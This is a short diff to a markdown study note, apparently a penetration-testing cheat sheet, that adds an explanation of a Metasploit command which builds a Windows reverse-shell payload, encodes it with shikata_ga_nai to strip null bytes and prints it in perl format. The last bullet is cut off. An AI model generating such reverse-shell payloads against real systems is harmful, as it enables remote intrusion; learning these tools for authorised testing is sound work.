@@ -9,7 +9,10 @@ type: note
 
 ## Selecting an Encoder
 
-
+#### Removing null Bytes
 ```bash
 msfpayload windows/shell_reverse_tcp LHOST=127.0.0.1 LPORT=4444 R | msfencode -b '\x00' -f perl -e x86/shikata_ga_nai
 ```
+- `-b '\x00'` removes null bytes
+- This outputs payload in perl format
+- `'R`
